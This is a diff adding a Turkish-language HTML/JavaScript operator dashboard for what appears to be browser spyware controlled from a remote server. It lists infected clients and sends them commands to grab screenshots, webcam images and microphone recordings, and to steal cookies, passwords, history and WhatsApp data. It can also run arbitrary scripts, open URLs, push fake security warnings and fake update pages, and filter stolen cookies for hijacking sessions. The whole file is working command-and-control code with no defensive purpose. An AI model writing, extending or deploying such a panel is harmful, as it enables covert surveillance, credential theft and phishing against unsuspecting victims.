@@ -1,0 +1,792 @@
+
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🔍 Advanced Tracker Dashboard</title>
+    <link rel="stylesheet" href="style.css">
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+</head>
+<body>
+    <div class="header">
+        <h1><i class="fas fa-shield-alt"></i> Advanced Tracker Dashboard</h1>
+        <div class="header-controls">
+            <button id="darkModeToggle" class="btn-icon" title="Dark Mode">
+                <i class="fas fa-moon"></i>
+            </button>
+            <button id="refreshBtn" class="btn-primary" onclick="updateClients()">
+                <i class="fas fa-sync-alt"></i> Yenile
+            </button>
+            <div class="status-indicator" id="connectionStatus">
+                <i class="fas fa-circle"></i> Bağlantı Durumu
+            </div>
+        </div>
+    </div>
+
+    <div class="dashboard">
+        <div class="stats-panel">
+            <div class="stat-card">
+                <i class="fas fa-users"></i>
+                <div>
+                    <h3 id="totalClients">0</h3>
+                    <p>Toplam Client</p>
+                </div>
+            </div>
+            <div class="stat-card">
+                <i class="fas fa-check-circle"></i>
+                <div>
+                    <h3 id="activeClients">0</h3>
+                    <p>Aktif Client</p>
+                </div>
+            </div>
+            <div class="stat-card">
+                <i class="fas fa-clock"></i>
+                <div>
+                    <h3 id="lastUpdate">-</h3>
+                    <p>Son Güncelleme</p>
+                </div>
+            </div>
+        </div>
+
+        <div class="search-panel">
+            <input type="text" id="searchInput" placeholder="🔍 Client ara..." class="search-input">
+            <select id="filterStatus" class="filter-select">
+                <option value="all">Tüm Durumlar</option>
+                <option value="active">Sadece Aktif</option>
+                <option value="inactive">Sadece Pasif</option>
+            </select>
+        </div>
+
+        <div id="clients" class="clients-container"></div>
+    </div>
+
+    <!-- Modals -->
+    <div id="screenshotModal" class="modal">
+        <div class="modal-content">
+            <span class="close">&times;</span>
+            <h2><i class="fas fa-camera"></i> Ekran Görüntüsü</h2>
+            <img id="modalScreenshot" src="" alt="Screenshot">
+            <div class="modal-actions">
+                <button onclick="downloadScreenshot()" class="btn-primary">
+                    <i class="fas fa-download"></i> İndir
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <div id="logsModal" class="modal">
+        <div class="modal-content large">
+            <span class="close">&times;</span>
+            <h2><i class="fas fa-list"></i> Detaylı Loglar</h2>
+            <div class="tabs">
+                <button class="tab-button active" onclick="switchTab('history')">Geçmiş</button>
+                <button class="tab-button" onclick="switchTab('whatsapp')">WhatsApp</button>
+                <button class="tab-button" onclick="switchTab('passwords')">Şifreler</button>
+                <button class="tab-button" onclick="switchTab('cookies')">Çerezler</button>
+            </div>
+            <div id="logsContent" class="logs-content"></div>
+        </div>
+    </div>
+
+    <script>
+        const serverUrl = 'https://8301ef1f-d51d-4950-9ffb-58ba98eacb71-00-1117f9poxg42u.pike.replit.dev/';
+        const wsUrl = 'wss://8301ef1f-d51d-4950-9ffb-58ba98eacb71-00-1117f9poxg42u.pike.replit.dev/';
+        
+        let displayNames = JSON.parse(localStorage.getItem('displayNames')) || {};
+        let screenshotStates = {};
+        let clientElements = {};
+        let websocket = null;
+        let isConnected = false;
+        let currentModal = null;
+        let currentClient = null;
+
+        const urlParams = new URLSearchParams(window.location.search);
+        const token = urlParams.get('token');
+
+        if (!token) {
+            alert('⚠️ Token bulunamadı! Lütfen URL\'ye ?token=YOUR_TOKEN ekleyin');
+        }
+
+        // Dark mode functionality
+        const darkModeToggle = document.getElementById('darkModeToggle');
+        const savedTheme = localStorage.getItem('theme') || 'light';
+        document.documentElement.setAttribute('data-theme', savedTheme);
+        updateDarkModeIcon();
+
+        darkModeToggle.addEventListener('click', () => {
+            const currentTheme = document.documentElement.getAttribute('data-theme');
+            const newTheme = currentTheme === 'dark' ? 'light' : 'dark';
+            document.documentElement.setAttribute('data-theme', newTheme);
+            localStorage.setItem('theme', newTheme);
+            updateDarkModeIcon();
+        });
+
+        function updateDarkModeIcon() {
+            const icon = darkModeToggle.querySelector('i');
+            const theme = document.documentElement.getAttribute('data-theme');
+            icon.className = theme === 'dark' ? 'fas fa-sun' : 'fas fa-moon';
+        }
+
+        // Search and filter functionality
+        document.getElementById('searchInput').addEventListener('input', filterClients);
+        document.getElementById('filterStatus').addEventListener('change', filterClients);
+
+        function filterClients() {
+            const searchTerm = document.getElementById('searchInput').value.toLowerCase();
+            const statusFilter = document.getElementById('filterStatus').value;
+
+            Object.keys(clientElements).forEach(clientId => {
+                const element = clientElements[clientId];
+                const displayName = (displayNames[clientId] || clientId).toLowerCase();
+                const isActive = element.querySelector('.status').textContent.includes('Aktif');
+                
+                const matchesSearch = displayName.includes(searchTerm) || clientId.toLowerCase().includes(searchTerm);
+                const matchesStatus = statusFilter === 'all' || 
+                    (statusFilter === 'active' && isActive) || 
+                    (statusFilter === 'inactive' && !isActive);
+
+                element.style.display = (matchesSearch && matchesStatus) ? 'block' : 'none';
+            });
+        }
+
+        // WebSocket connection with auto-reconnect
+        function connectWebSocket() {
+            try {
+                websocket = new WebSocket(wsUrl);
+                
+                websocket.onopen = () => {
+                    console.log('🟢 WebSocket bağlandı');
+                    isConnected = true;
+                    updateConnectionStatus(true);
+                    updateClients();
+                };
+
+                websocket.onmessage = (event) => {
+                    try {
+                        const data = JSON.parse(event.data);
+                        console.log('📨 WebSocket mesajı:', data);
+                        updateClients();
+                    } catch (e) {
+                        console.error('❌ WebSocket mesaj parse hatası:', e);
+                    }
+                };
+
+                websocket.onclose = () => {
+                    console.log('🔴 WebSocket bağlantısı kesildi');
+                    isConnected = false;
+                    updateConnectionStatus(false);
+                    setTimeout(connectWebSocket, 3000);
+                };
+
+                websocket.onerror = (error) => {
+                    console.error('❌ WebSocket hatası:', error);
+                    isConnected = false;
+                    updateConnectionStatus(false);
+                };
+            } catch (error) {
+                console.error('❌ WebSocket bağlantı hatası:', error);
+                setTimeout(connectWebSocket, 5000);
+            }
+        }
+
+        function updateConnectionStatus(connected) {
+            const statusElement = document.getElementById('connectionStatus');
+            const icon = statusElement.querySelector('i');
+            
+            if (connected) {
+                statusElement.className = 'status-indicator connected';
+                icon.className = 'fas fa-circle';
+                statusElement.innerHTML = '<i class="fas fa-circle"></i> Bağlı';
+            } else {
+                statusElement.className = 'status-indicator disconnected';
+                icon.className = 'fas fa-times-circle';
+                statusElement.innerHTML = '<i class="fas fa-times-circle"></i> Bağlantı Kesildi';
+            }
+        }
+
+        async function updateClients() {
+            try {
+                const response = await fetch(`${serverUrl}/clients?token=${encodeURIComponent(token)}`);
+                if (!response.ok) {
+                    throw new Error(`HTTP ${response.status}: ${response.statusText}`);
+                }
+                
+                const clients = await response.json();
+                const clientsContainer = document.getElementById('clients');
+                
+                // Update stats
+                document.getElementById('totalClients').textContent = clients.length;
+                document.getElementById('activeClients').textContent = clients.filter(c => c.isActive).length;
+                document.getElementById('lastUpdate').textContent = new Date().toLocaleTimeString('tr-TR');
+
+                clients.forEach(({ clientId, isActive }) => {
+                    if (!clientElements[clientId]) {
+                        createClientElement(clientId, isActive);
+                    } else {
+                        updateClientStatus(clientId, isActive);
+                    }
+                });
+
+                // Remove disconnected clients
+                Object.keys(clientElements).forEach(clientId => {
+                    if (!clients.some(c => c.clientId === clientId)) {
+                        clientElements[clientId].remove();
+                        delete clientElements[clientId];
+                        delete screenshotStates[clientId];
+                    }
+                });
+
+                filterClients(); // Apply current filters
+            } catch (error) {
+                console.error('❌ Client güncelleme hatası:', error);
+                showNotification('Bağlantı hatası: ' + error.message, 'error');
+            }
+        }
+
+        function createClientElement(clientId, isActive) {
+            const displayName = displayNames[clientId] || clientId;
+            const div = document.createElement('div');
+            div.className = 'client-card collapsed';
+            div.id = `client_${clientId}`;
+            
+            div.innerHTML = `
+                <div class="client-header" onclick="toggleClient('${clientId}')">
+                    <div class="client-info">
+                        <h3>
+                            <i class="fas fa-desktop"></i>
+                            <span class="display-name" ondblclick="editDisplayName('${clientId}')">${displayName}</span>
+                            <span class="status ${isActive ? 'active' : 'inactive'}">[${isActive ? 'Aktif' : 'Pasif'}]</span>
+                        </h3>
+                        <div class="client-meta">
+                            <span class="client-id">ID: ${clientId}</span>
+                            <span class="last-seen" id="lastSeen_${clientId}">Son görülme: Az önce</span>
+                        </div>
+                    </div>
+                    <div class="client-actions">
+                        <button class="btn-icon" onclick="event.stopPropagation(); showClientLogs('${clientId}')" title="Logları Görüntüle">
+                            <i class="fas fa-history"></i>
+                        </button>
+                        <button class="btn-icon danger" onclick="event.stopPropagation(); deleteClient('${clientId}')" title="Client'ı Sil">
+                            <i class="fas fa-trash"></i>
+                        </button>
+                        <i class="fas fa-chevron-down toggle-icon"></i>
+                    </div>
+                </div>
+
+                <div class="client-content">
+                    <div class="action-groups">
+                        <div class="action-group">
+                            <h4><i class="fas fa-camera"></i> Görüntü İşlemleri</h4>
+                            <div class="button-grid">
+                                <button onclick="sendCommand('${clientId}', 'getScreenshot')" class="btn-action">
+                                    <i class="fas fa-desktop"></i> Ekran Görüntüsü
+                                </button>
+                                <button onclick="sendCommand('${clientId}', 'captureCamera')" class="btn-action">
+                                    <i class="fas fa-video"></i> Kamera
+                                </button>
+                                <button onclick="showLatestScreenshot('${clientId}')" class="btn-action">
+                                    <i class="fas fa-eye"></i> Son Görüntü
+                                </button>
+                            </div>
+                        </div>
+
+                        <div class="action-group">
+                            <h4><i class="fas fa-database"></i> Veri Toplama</h4>
+                            <div class="button-grid">
+                                <button onclick="sendCommand('${clientId}', 'getCookies')" class="btn-action">
+                                    <i class="fas fa-cookie-bite"></i> Çerezler
+                                </button>
+                                <button onclick="sendCommand('${clientId}', 'getHistory')" class="btn-action">
+                                    <i class="fas fa-history"></i> Geçmiş
+                                </button>
+                                <button onclick="sendCommand('${clientId}', 'recordMic')" class="btn-action">
+                                    <i class="fas fa-microphone"></i> Ses Kaydet
+                                </button>
+                            </div>
+                        </div>
+
+                        <div class="action-group">
+                            <h4><i class="fas fa-cogs"></i> Script İşlemleri</h4>
+                            <div class="script-section">
+                                <textarea id="script_${clientId}" class="script-input" placeholder='{"type": "alert", "action": "", "selector": "", "value": "Merhaba!"}'></textarea>
+                                <div class="script-buttons">
+                                    <button onclick="sendScript('${clientId}')" class="btn-action">
+                                        <i class="fas fa-play"></i> Script Çalıştır
+                                    </button>
+                                    <button onclick="sendActiveTabScript('${clientId}')" class="btn-action">
+                                        <i class="fas fa-browser"></i> Aktif Sekme
+                                    </button>
+                                    <button onclick="loadScriptTemplate('${clientId}', 'alert')" class="btn-template">Alert</button>
+                                    <button onclick="loadScriptTemplate('${clientId}', 'dom')" class="btn-template">DOM</button>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="action-group">
+                            <h4><i class="fas fa-browser"></i> Sekme Yönetimi</h4>
+                            <div class="tab-management">
+                                <select id="tab_select_${clientId}" class="tab-select">
+                                    <option value="">Sekme seçin...</option>
+                                </select>
+                                <div class="tab-buttons">
+                                    <button onclick="captureTabScreenshot('${clientId}')" class="btn-action">
+                                        <i class="fas fa-camera"></i> Sekme SS
+                                    </button>
+                                    <button onclick="closeSelectedTab('${clientId}')" class="btn-action danger">
+                                        <i class="fas fa-times"></i> Sekmeyi Kapat
+                                    </button>
+                                </div>
+                                <div class="url-section">
+                                    <input type="url" id="url_input_${clientId}" placeholder="https://example.com" class="url-input">
+                                    <button onclick="openUrl('${clientId}')" class="btn-action">
+                                        <i class="fas fa-external-link-alt"></i> URL Aç
+                                    </button>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="action-group">
+                            <h4><i class="fas fa-exclamation-triangle"></i> Özel İşlemler</h4>
+                            <div class="special-actions">
+                                <textarea id="fake_update_${clientId}" class="script-input" placeholder="Sahte güncelleme için HTML kodu..."></textarea>
+                                <div class="button-grid">
+                                    <button onclick="sendFakeNotification('${clientId}')" class="btn-action warning">
+                                        <i class="fas fa-bell"></i> Sahte Bildirim
+                                    </button>
+                                    <button onclick="sendFakeUpdate('${clientId}')" class="btn-action warning">
+                                        <i class="fas fa-sync"></i> Sahte Güncelleme
+                                    </button>
+                                    <button onclick="parseCookies('${clientId}')" class="btn-action">
+                                        <i class="fas fa-cookie"></i> Cookie Ayrıştır
+                                    </button>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="results-section">
+                        <div id="screenshot_${clientId}" class="screenshot-container"></div>
+                        <div id="error_${clientId}" class="error-messages"></div>
+                        <div id="tabs_${clientId}" class="tabs-list"></div>
+                    </div>
+                </div>
+            `;
+            
+            document.getElementById('clients').appendChild(div);
+            clientElements[clientId] = div;
+            updateTabs(clientId);
+        }
+
+        function updateClientStatus(clientId, isActive) {
+            const statusSpan = clientElements[clientId]?.querySelector('.status');
+            if (statusSpan) {
+                statusSpan.textContent = `[${isActive ? 'Aktif' : 'Pasif'}]`;
+                statusSpan.className = `status ${isActive ? 'active' : 'inactive'}`;
+            }
+            updateTabs(clientId);
+        }
+
+        function toggleClient(clientId) {
+            const clientDiv = clientElements[clientId];
+            if (clientDiv) {
+                clientDiv.classList.toggle('collapsed');
+                const icon = clientDiv.querySelector('.toggle-icon');
+                icon.className = clientDiv.classList.contains('collapsed') ? 'fas fa-chevron-down toggle-icon' : 'fas fa-chevron-up toggle-icon';
+            }
+        }
+
+        function editDisplayName(clientId) {
+            const span = event.target;
+            const currentName = span.textContent;
+            const newName = prompt('Yeni görünen ad:', currentName);
+            if (newName && newName !== currentName) {
+                displayNames[clientId] = newName;
+                localStorage.setItem('displayNames', JSON.stringify(displayNames));
+                span.textContent = newName;
+                showNotification('✅ Görünen ad güncellendi', 'success');
+            }
+        }
+
+        async function updateTabs(clientId) {
+            try {
+                const response = await fetch(`${serverUrl}/getlog?clientId=${clientId}&type=tabs&token=${encodeURIComponent(token)}`);
+                if (!response.ok) return;
+                
+                const logs = await response.json();
+                if (!logs || logs.length === 0) return;
+
+                const tabSelect = document.getElementById(`tab_select_${clientId}`);
+                if (!tabSelect) return;
+
+                tabSelect.innerHTML = '<option value="">Sekme seçin...</option>';
+                
+                const tabs = logs[0].data || [];
+                tabs.forEach(tab => {
+                    const option = document.createElement('option');
+                    option.value = tab.id;
+                    option.textContent = `${tab.title.substring(0, 50)}${tab.title.length > 50 ? '...' : ''} ${tab.active ? '(Aktif)' : ''}`;
+                    tabSelect.appendChild(option);
+                });
+
+                // Update tabs display
+                const tabsDiv = document.getElementById(`tabs_${clientId}`);
+                if (tabsDiv) {
+                    tabsDiv.innerHTML = `
+                        <h5><i class="fas fa-browser"></i> Açık Sekmeler (${tabs.length})</h5>
+                        <div class="tab-list">
+                            ${tabs.map(tab => `
+                                <div class="tab-item ${tab.active ? 'active-tab' : ''}">
+                                    <i class="fas fa-globe"></i>
+                                    <span class="tab-title">${tab.title}</span>
+                                    <span class="tab-url">${tab.url}</span>
+                                </div>
+                            `).join('')}
+                        </div>
+                    `;
+                }
+            } catch (error) {
+                console.error('❌ Tab güncelleme hatası:', error);
+            }
+        }
+
+        function loadScriptTemplate(clientId, type) {
+            const scriptInput = document.getElementById(`script_${clientId}`);
+            const templates = {
+                alert: '{"type": "alert", "action": "", "selector": "", "value": "Merhaba Dünya!"}',
+                dom: '{"type": "dom", "action": "changeText", "selector": "h1", "value": "Yeni Başlık"}'
+            };
+            scriptInput.value = templates[type] || '';
+        }
+
+        async function sendCommand(clientId, command, payload = '') {
+            try {
+                console.log(`📤 Komut gönderiliyor: ${command} -> ${clientId}`);
+                showNotification(`⏳ ${command} komutu gönderiliyor...`, 'info');
+                
+                const response = await fetch(`${serverUrl}/sendCommand`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ clientId, command, payload, token })
+                });
+
+                if (!response.ok) {
+                    const errorText = await response.text();
+                    throw new Error(`Sunucu hatası: ${response.status} - ${errorText}`);
+                }
+
+                const result = await response.json();
+                showNotification('✅ ' + result.message, 'success');
+                
+                // Auto-refresh after command
+                setTimeout(() => updateClients(), 1000);
+            } catch (error) {
+                console.error('❌ Komut gönderme hatası:', error);
+                showNotification('❌ Hata: ' + error.message, 'error');
+            }
+        }
+
+        function sendScript(clientId) {
+            const scriptInput = document.getElementById(`script_${clientId}`).value.trim();
+            if (!scriptInput) {
+                showNotification('⚠️ Script kodu girin!', 'warning');
+                return;
+            }
+            
+            try {
+                const payload = JSON.parse(scriptInput);
+                sendCommand(clientId, 'executeScript', JSON.stringify(payload));
+            } catch (e) {
+                showNotification('❌ Geçersiz JSON formatı: ' + e.message, 'error');
+            }
+        }
+
+        function sendActiveTabScript(clientId) {
+            sendScript(clientId); // Same functionality
+        }
+
+        function captureTabScreenshot(clientId) {
+            const tabSelect = document.getElementById(`tab_select_${clientId}`);
+            const tabId = tabSelect.value;
+            if (!tabId) {
+                showNotification('⚠️ Lütfen bir sekme seçin!', 'warning');
+                return;
+            }
+            sendCommand(clientId, 'getScreenshot', JSON.stringify({ tabId }));
+        }
+
+        function closeSelectedTab(clientId) {
+            const tabSelect = document.getElementById(`tab_select_${clientId}`);
+            const tabId = tabSelect.value;
+            if (!tabId) {
+                showNotification('⚠️ Kapatılacak sekmeyi seçin!', 'warning');
+                return;
+            }
+            if (confirm('Bu sekmeyi kapatmak istediğinizden emin misiniz?')) {
+                sendCommand(clientId, 'closeTab', JSON.stringify({ tabId }));
+            }
+        }
+
+        function openUrl(clientId) {
+            const urlInput = document.getElementById(`url_input_${clientId}`);
+            const url = urlInput.value.trim();
+            if (!url) {
+                showNotification('⚠️ URL girin!', 'warning');
+                return;
+            }
+            sendCommand(clientId, 'openUrl', JSON.stringify({ url }));
+        }
+
+        function sendFakeNotification(clientId) {
+            const payload = {
+                type: 'dom',
+                action: '',
+                selector: '',
+                value: '🚨 ÖNEMLI GÜVENLİK UYARISI: Hesabınız risk altında!'
+            };
+            sendCommand(clientId, 'executeScript', JSON.stringify(payload));
+        }
+
+        function sendFakeUpdate(clientId) {
+            const htmlContent = document.getElementById(`fake_update_${clientId}`).value.trim();
+            if (!htmlContent) {
+                showNotification('⚠️ HTML içeriği girin!', 'warning');
+                return;
+            }
+            const payload = {
+                type: 'dom',
+                action: 'changeText',
+                selector: 'body',
+                value: htmlContent
+            };
+            sendCommand(clientId, 'executeScript', JSON.stringify(payload));
+        }
+
+        async function parseCookies(clientId) {
+            const scriptInput = document.getElementById(`script_${clientId}`).value.trim();
+            if (!scriptInput) {
+                showNotification('⚠️ Cookie paketini girin!', 'warning');
+                return;
+            }
+
+            try {
+                const targetCookies = JSON.parse(scriptInput);
+                if (!Array.isArray(targetCookies)) {
+                    throw new Error('Cookie paketi bir dizi olmalı');
+                }
+
+                const response = await fetch(`${serverUrl}/getlog?clientId=${clientId}&type=cookies&token=${encodeURIComponent(token)}`);
+                if (!response.ok) throw new Error('Cookie verileri alınamadı');
+
+                const logs = await response.json();
+                if (!logs || logs.length === 0) {
+                    showNotification('⚠️ Bu client\'a ait çerez bulunamadı', 'warning');
+                    return;
+                }
+
+                const clientCookies = logs[0].data;
+                const matchedCookies = clientCookies.filter(clientCookie => 
+                    targetCookies.some(targetCookie => 
+                        (targetCookie.name && clientCookie.name === targetCookie.name) &&
+                        (!targetCookie.domain || clientCookie.domain === targetCookie.domain)
+                    )
+                );
+
+                const resultText = matchedCookies.length > 0 ? 
+                    `✅ ${matchedCookies.length} eşleşen çerez bulundu:\n${JSON.stringify(matchedCookies, null, 2)}` :
+                    '❌ Eşleşen çerez bulunamadı';
+                
+                navigator.clipboard.writeText(JSON.stringify(matchedCookies, null, 2));
+                showNotification('📋 Sonuç panoya kopyalandı', 'success');
+                console.log('Cookie ayrıştırma sonucu:', resultText);
+            } catch (error) {
+                showNotification('❌ Cookie ayrıştırma hatası: ' + error.message, 'error');
+            }
+        }
+
+        async function deleteClient(clientId) {
+            if (!confirm(`"${displayNames[clientId] || clientId}" client'ını silmek istediğinizden emin misiniz?`)) return;
+
+            try {
+                const response = await fetch(`${serverUrl}/deleteClient?clientId=${clientId}&token=${encodeURIComponent(token)}`);
+                if (!response.ok) {
+                    const errorText = await response.text();
+                    throw new Error(`Sunucu hatası: ${response.status} - ${errorText}`);
+                }
+
+                const result = await response.json();
+                showNotification('✅ ' + result.message, 'success');
+                
+                // Remove from UI
+                if (clientElements[clientId]) {
+                    clientElements[clientId].remove();
+                    delete clientElements[clientId];
+                    delete screenshotStates[clientId];
+                    delete displayNames[clientId];
+                    localStorage.setItem('displayNames', JSON.stringify(displayNames));
+                }
+            } catch (error) {
+                console.error('❌ Client silme hatası:', error);
+                showNotification('❌ Hata: ' + error.message, 'error');
+            }
+        }
+
+        async function showLatestScreenshot(clientId, autoShow = false) {
+            try {
+                const response = await fetch(`${serverUrl}/getlog?clientId=${clientId}&type=screenshot&token=${encodeURIComponent(token)}`);
+                if (!response.ok) return;
+
+                const logs = await response.json();
+                if (!logs || logs.length === 0) {
+                    showNotification('⚠️ Screenshot bulunamadı', 'warning');
+                    return;
+                }
+
+                const latestLog = logs[logs.length - 1];
+                if (latestLog.data && typeof latestLog.data === 'string' && latestLog.data.startsWith('/files/')) {
+                    const imgUrl = serverUrl + latestLog.data + `?token=${encodeURIComponent(token)}`;
+                    
+                    if (autoShow) {
+                        const container = document.getElementById(`screenshot_${clientId}`);
+                        container.innerHTML = `
+                            <div class="screenshot-preview">
+                                <img src="${imgUrl}" alt="Screenshot" onclick="showImageModal('${imgUrl}')">
+                                <div class="screenshot-info">
+                                    <small>${new Date(latestLog.timestamp).toLocaleString('tr-TR')}</small>
+                                </div>
+                            </div>
+                        `;
+                        screenshotStates[clientId] = true;
+                    } else {
+                        showImageModal(imgUrl);
+                    }
+                } else {
+                    showNotification('❌ Screenshot verisi geçersiz', 'error');
+                }
+            } catch (error) {
+                console.error('❌ Screenshot gösterme hatası:', error);
+                showNotification('❌ Screenshot gösterilemiyor: ' + error.message, 'error');
+            }
+        }
+
+        function showImageModal(imgSrc) {
+            const modal = document.getElementById('screenshotModal');
+            const modalImg = document.getElementById('modalScreenshot');
+            modalImg.src = imgSrc;
+            modal.style.display = 'block';
+            currentModal = modal;
+        }
+
+        function downloadScreenshot() {
+            const img = document.getElementById('modalScreenshot');
+            const link = document.createElement('a');
+            link.download = `screenshot_${Date.now()}.png`;
+            link.href = img.src;
+            link.click();
+        }
+
+        async function showClientLogs(clientId) {
+            const modal = document.getElementById('logsModal');
+            currentClient = clientId;
+            modal.style.display = 'block';
+            currentModal = modal;
+            await switchTab('history');
+        }
+
+        async function switchTab(logType) {
+            // Update tab buttons
+            document.querySelectorAll('.tab-button').forEach(btn => btn.classList.remove('active'));
+            event.target.classList.add('active');
+
+            const content = document.getElementById('logsContent');
+            content.innerHTML = '<div class="loading"><i class="fas fa-spinner fa-spin"></i> Yükleniyor...</div>';
+
+            try {
+                const response = await fetch(`${serverUrl}/getlog?clientId=${currentClient}&type=${logType}&token=${encodeURIComponent(token)}`);
+                if (!response.ok) throw new Error('Log verileri alınamadı');
+
+                const logs = await response.json();
+                if (!logs || logs.length === 0) {
+                    content.innerHTML = '<div class="no-data">Bu tür için log bulunamadı</div>';
+                    return;
+                }
+
+                let html = '<div class="logs-list">';
+                logs.forEach(log => {
+                    html += `
+                        <div class="log-item">
+                            <div class="log-header">
+                                <span class="log-time">${new Date(log.timestamp).toLocaleString('tr-TR')}</span>
+                                <span class="log-type">${log.type}</span>
+                            </div>
+                            <div class="log-content">
+                                <pre>${JSON.stringify(log.data, null, 2)}</pre>
+                            </div>
+                        </div>
+                    `;
+                });
+                html += '</div>';
+                content.innerHTML = html;
+            } catch (error) {
+                content.innerHTML = `<div class="error">❌ Hata: ${error.message}</div>`;
+            }
+        }
+
+        function showNotification(message, type = 'info') {
+            const notification = document.createElement('div');
+            notification.className = `notification ${type}`;
+            notification.innerHTML = `
+                <i class="fas ${type === 'success' ? 'fa-check-circle' : type === 'error' ? 'fa-exclamation-circle' : type === 'warning' ? 'fa-exclamation-triangle' : 'fa-info-circle'}"></i>
+                ${message}
+            `;
+            
+            document.body.appendChild(notification);
+            
+            setTimeout(() => notification.classList.add('show'), 100);
+            setTimeout(() => {
+                notification.classList.remove('show');
+                setTimeout(() => notification.remove(), 300);
+            }, 3000);
+        }
+
+        // Modal functionality
+        document.addEventListener('click', (e) => {
+            if (e.target.classList.contains('close')) {
+                e.target.closest('.modal').style.display = 'none';
+                currentModal = null;
+            }
+            if (e.target.classList.contains('modal')) {
+                e.target.style.display = 'none';
+                currentModal = null;
+            }
+        });
+
+        // Keyboard shortcuts
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'Escape' && currentModal) {
+                currentModal.style.display = 'none';
+                currentModal = null;
+            }
+            if (e.ctrlKey && e.key === 'r') {
+                e.preventDefault();
+                updateClients();
+            }
+        });
+
+        // Initialize app
+        function startApp() {
+            connectWebSocket();
+            updateClients();
+            setInterval(updateClients, 15000); // 15 saniyede bir güncelle
+            
+            // Show welcome message
+            setTimeout(() => {
+                showNotification('🎉 Advanced Tracker Dashboard başlatıldı!', 'success');
+            }, 1000);
+        }
+
+        // Start the application
+        startApp();
+    </script>
+</body>
+</html>
